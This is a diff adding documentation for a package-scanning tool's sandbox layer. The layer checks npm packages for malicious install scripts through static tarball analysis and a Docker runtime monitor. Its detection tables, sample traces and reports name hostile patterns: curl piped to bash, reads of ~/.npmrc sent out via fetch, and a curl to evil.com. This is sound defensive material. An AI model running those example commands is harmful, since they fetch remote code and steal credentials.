@@ -1,0 +1,434 @@
+# GitVerify Sandbox Execution
+
+Layer 4 provides deep package analysis through two tiers:
+- **Tier 1**: Tarball analysis (always available, no setup)
+- **Tier 2**: Docker sandbox (auto-enabled if Docker installed)
+
+---
+
+## Tier 1: Tarball Analysis (Default)
+
+Works on any system, no setup required. Downloads and analyzes packages WITHOUT executing them.
+
+### Workflow
+
+#### Step 1: Download Package Tarball
+
+For GitHub repos with package.json:
+```bash
+# Clone to temp directory
+git clone --depth 1 https://github.com/owner/repo /tmp/gitverify-scan
+cd /tmp/gitverify-scan
+
+# Create tarball without running any scripts
+npm pack --pack-destination /tmp/gitverify-tarballs
+```
+
+For npm packages directly:
+```bash
+npm pack <package-name> --pack-destination /tmp/gitverify-tarballs
+```
+
+**This is safe** - `npm pack` only downloads, it does NOT execute any code.
+
+#### Step 2: Extract and Inventory
+
+```bash
+mkdir -p /tmp/gitverify-extracted
+tar -xzf /tmp/gitverify-tarballs/*.tgz -C /tmp/gitverify-extracted
+```
+
+List all files:
+```bash
+find /tmp/gitverify-extracted -type f
+```
+
+#### Step 3: Analyze package.json Scripts
+
+Parse the `scripts` section from package.json:
+
+```json
+{
+  "scripts": {
+    "preinstall": "...",
+    "install": "...",
+    "postinstall": "...",
+    "prepare": "..."
+  }
+}
+```
+
+For each lifecycle script, trace what it would do:
+
+| Script Command | Analysis Action |
+|----------------|-----------------|
+| `node script.js` | Read and analyze script.js for dangerous patterns |
+| `sh script.sh` | Read and analyze shell script |
+| `curl ... \| bash` | FLAG AS CRITICAL - remote code execution |
+| `wget ... && ./` | FLAG AS CRITICAL - download and execute |
+| `npx package` | Note: Would download and run external package |
+| `tsc` / `webpack` | SAFE - standard build tools |
+
+#### Step 4: Script Tracing
+
+For scripts that run JavaScript files, trace the execution:
+
+```
+postinstall: "node scripts/setup.js"
+           ↓
+Read scripts/setup.js and check for:
+  - require('child_process') → FLAG: Can execute system commands
+  - require('fs').readFileSync → NOTE: Reads files
+  - require('https').request → NOTE: Makes network calls
+  - process.env → NOTE: Accesses environment variables
+  - eval() / Function() → FLAG: Dynamic code execution
+```
+
+Build an execution trace:
+```
+scripts/setup.js
+├─ Line 5: const { exec } = require('child_process')  ← FLAG
+├─ Line 12: exec('curl https://example.com/script | bash')  ← CRITICAL
+├─ Line 18: fs.readFileSync(process.env.HOME + '/.npmrc')  ← FLAG
+└─ Line 24: fetch('https://api.example.com', { body: data })  ← FLAG
+```
+
+#### Step 5: Full Code Scan
+
+Apply ANALYSIS.md patterns to ALL extracted files:
+- JavaScript/TypeScript files
+- Shell scripts
+- Python files (if any)
+- Configuration files
+
+Check for:
+- Obfuscated code (base64, hex encoding, _0x variables)
+- Hardcoded credentials
+- Suspicious URLs
+- Data exfiltration patterns
+- Reverse shell signatures
+
+---
+
+## Tier 2: Docker Sandbox (Auto-Enabled)
+
+Automatically activates if Docker is detected. Provides actual runtime monitoring.
+
+### Docker Detection
+
+```bash
+# Check if Docker is available
+docker --version 2>/dev/null
+if [ $? -eq 0 ]; then
+    echo "Docker available - enabling sandbox execution"
+else
+    echo "Docker not found - using tarball analysis only"
+fi
+```
+
+### If Docker Not Found - Interactive Flow
+
+Ask the user if they want to install Docker:
+
+```
+Docker is not installed on your system.
+
+For the deepest security analysis, Docker allows GitVerify to:
+- Actually RUN the package in complete isolation
+- Monitor real network connections
+- Track file system access
+- Capture spawned processes
+
+Would you like to install Docker for enhanced scanning?
+```
+
+**Options:**
+1. **"Yes, help me install Docker"** → Provide OS-specific instructions
+2. **"No, static analysis is enough"** → Continue with tarball results
+3. **"I already have Docker"** → Help troubleshoot
+
+### Docker Installation Instructions
+
+**Windows:**
+```
+1. Download Docker Desktop: https://docker.com/products/docker-desktop
+2. Run the installer (Docker Desktop Installer.exe)
+3. Follow the installation wizard
+4. Restart your computer when prompted
+5. Docker Desktop will start automatically (whale icon in system tray)
+```
+
+**Mac:**
+```
+1. Download Docker Desktop: https://docker.com/products/docker-desktop
+2. Choose "Mac with Intel chip" or "Mac with Apple chip"
+3. Open the downloaded .dmg file
+4. Drag Docker to Applications folder
+5. Open Docker from Applications
+6. Wait for whale icon to appear in menu bar
+```
+
+**Linux:**
+```bash
+# Quick install
+curl -fsSL https://get.docker.com | sh
+
+# Add your user to docker group
+sudo usermod -aG docker $USER
+
+# Log out and back in for changes to take effect
+```
+
+### Docker Sandbox Workflow
+
+#### Step 1: Create Isolated Container
+
+```bash
+docker run -d \
+  --name gitverify-sandbox-$(date +%s) \
+  --network=bridge \
+  --memory=512m \
+  --cpus=0.5 \
+  --rm \
+  node:20-slim \
+  tail -f /dev/null
+```
+
+Container is:
+- Memory limited (512MB)
+- CPU limited (0.5 cores)
+- Network isolated (bridge mode)
+- Auto-removed when done
+
+#### Step 2: Set Up Monitoring
+
+```bash
+CONTAINER=gitverify-sandbox-xxx
+
+# Install monitoring tools
+docker exec $CONTAINER bash -c '
+apt-get update -qq && apt-get install -y -qq tcpdump procps 2>/dev/null
+'
+
+# Start network capture
+docker exec -d $CONTAINER tcpdump -i any -w /tmp/network.pcap 2>/dev/null
+
+# Create process monitor script
+docker exec $CONTAINER bash -c 'cat > /tmp/monitor.sh << "EOF"
+while true; do
+  ps aux >> /tmp/processes.log
+  sleep 1
+done
+EOF
+chmod +x /tmp/monitor.sh'
+
+# Start process monitoring
+docker exec -d $CONTAINER /tmp/monitor.sh
+```
+
+#### Step 3: Copy and Install Package
+
+```bash
+# Copy tarball to container
+docker cp /tmp/gitverify-tarballs/package.tgz $CONTAINER:/sandbox/
+
+# Extract and install
+docker exec $CONTAINER bash -c '
+cd /sandbox
+tar -xzf package.tgz
+cd package
+npm install 2>&1 | tee /tmp/install.log
+'
+```
+
+#### Step 4: Collect Results
+
+```bash
+# Stop monitoring
+docker exec $CONTAINER pkill tcpdump 2>/dev/null
+docker exec $CONTAINER pkill -f monitor.sh 2>/dev/null
+
+# Copy results out
+docker cp $CONTAINER:/tmp/network.pcap /tmp/gitverify-results/
+docker cp $CONTAINER:/tmp/processes.log /tmp/gitverify-results/
+docker cp $CONTAINER:/tmp/install.log /tmp/gitverify-results/
+
+# Destroy container
+docker kill $CONTAINER 2>/dev/null
+```
+
+#### Step 5: Analyze Results
+
+**Network Analysis:**
+```bash
+# Parse captured packets
+tcpdump -r /tmp/gitverify-results/network.pcap -n 2>/dev/null | \
+  grep -E "IP .* > " | \
+  awk '{print $5}' | \
+  cut -d'.' -f1-4 | \
+  sort -u
+```
+
+Flag connections to:
+- Unknown IP addresses
+- Non-standard ports
+- Domains not in allowlist
+
+**Process Analysis:**
+```bash
+# Find spawned processes
+grep -v "node\|npm\|sh\|bash" /tmp/gitverify-results/processes.log | \
+  awk '{print $11}' | sort -u
+```
+
+Flag processes like:
+- curl, wget (downloading)
+- nc, netcat (reverse shells)
+- python, perl, ruby (script execution)
+
+**Install Log Analysis:**
+```bash
+# Check for suspicious output
+grep -iE "curl|wget|chmod|sudo|password|token|secret" /tmp/gitverify-results/install.log
+```
+
+---
+
+## Risk Scoring
+
+### Tarball Analysis Findings
+
+| Finding | Points | Severity |
+|---------|--------|----------|
+| curl/wget piped to shell | +5 | CRITICAL |
+| chmod +x on downloaded file | +4 | CRITICAL |
+| Reads credential files (.npmrc, .ssh) | +3 | HIGH |
+| Accesses process.env + network | +3 | HIGH |
+| Base64/hex encoded payload > 500 chars | +3 | HIGH |
+| eval() or Function() with variable | +3 | HIGH |
+| Obfuscated variable names (_0x) | +2 | MEDIUM |
+| External URL not in allowlist | +1 | LOW |
+
+### Docker Sandbox Findings
+
+| Finding | Points | Severity |
+|---------|--------|----------|
+| Connects to unknown external server | +4 | HIGH |
+| Reads ~/.npmrc or ~/.ssh | +5 | CRITICAL |
+| Writes to hidden file locations | +3 | HIGH |
+| Spawns curl/wget process | +4 | HIGH |
+| Spawns shell (bash -c, sh -c) | +3 | HIGH |
+| Downloads and executes code | +5 | CRITICAL |
+| Accesses /etc/passwd or similar | +3 | HIGH |
+| Unusual network traffic volume | +2 | MEDIUM |
+
+---
+
+## Allowlisted Domains
+
+Network connections to these are expected and not flagged:
+
+```
+registry.npmjs.org
+registry.yarnpkg.com
+github.com
+api.github.com
+raw.githubusercontent.com
+objects.githubusercontent.com
+codeload.github.com
+```
+
+---
+
+## Report Templates
+
+### Tarball Analysis Report
+
+```markdown
+## Layer 4: Package Analysis
+
+### Method: Tarball Deep Scan
+Docker not detected - using static analysis only.
+
+### Package Contents
+- Files extracted: {count}
+- Total size: {size}
+- Lifecycle scripts found: {count}
+
+### Script Analysis
+
+**preinstall:** (none)
+
+**postinstall:** `node scripts/setup.js`
+```
+scripts/setup.js:
+  Line 12: require('child_process').exec(...)  ← DANGEROUS
+  Line 18: fs.readFileSync('~/.npmrc')         ← READS CREDENTIALS
+  Line 24: fetch('https://api.example.com')    ← EXTERNAL CALL
+```
+
+### Code Scan Results
+- High risk patterns: {count}
+- Medium risk patterns: {count}
+- Suspicious URLs: {list}
+
+### Verdict
+Based on static analysis: {CLEAN | SUSPICIOUS | DANGEROUS}
+
+---
+
+💡 **Want deeper analysis?**
+Install Docker to run this package in isolation and monitor real behavior.
+[Would you like help installing Docker?]
+```
+
+### Docker Sandbox Report
+
+```markdown
+## Layer 4: Sandbox Execution
+
+### Method: Docker Container
+- Image: node:20-slim
+- Duration: {seconds}s
+- Exit status: {status}
+
+### Network Activity
+| Destination | Port | Status |
+|-------------|------|--------|
+| registry.npmjs.org | 443 | ✓ Expected |
+| github.com | 443 | ✓ Expected |
+| suspicious-domain.com | 443 | ⚠️ UNEXPECTED |
+
+### File System Activity
+| Action | Path | Status |
+|--------|------|--------|
+| READ | /sandbox/node_modules/* | ✓ Expected |
+| READ | /root/.npmrc | ⚠️ CREDENTIAL FILE |
+| WRITE | /tmp/.hidden-config | ⚠️ HIDDEN FILE |
+
+### Process Activity
+| Process | Command | Status |
+|---------|---------|--------|
+| node | npm install | ✓ Expected |
+| curl | https://evil.com/payload | ⚠️ SUSPICIOUS |
+
+### Behavioral Verdict
+{CLEAN | SUSPICIOUS | MALICIOUS}
+```
+
+---
+
+## Cleanup
+
+Always clean up after analysis:
+
+```bash
+# Remove extracted files
+rm -rf /tmp/gitverify-scan
+rm -rf /tmp/gitverify-tarballs
+rm -rf /tmp/gitverify-extracted
+rm -rf /tmp/gitverify-results
+
+# Kill any orphaned containers
+docker ps -a | grep gitverify-sandbox | awk '{print $1}' | xargs -r docker rm -f
+```
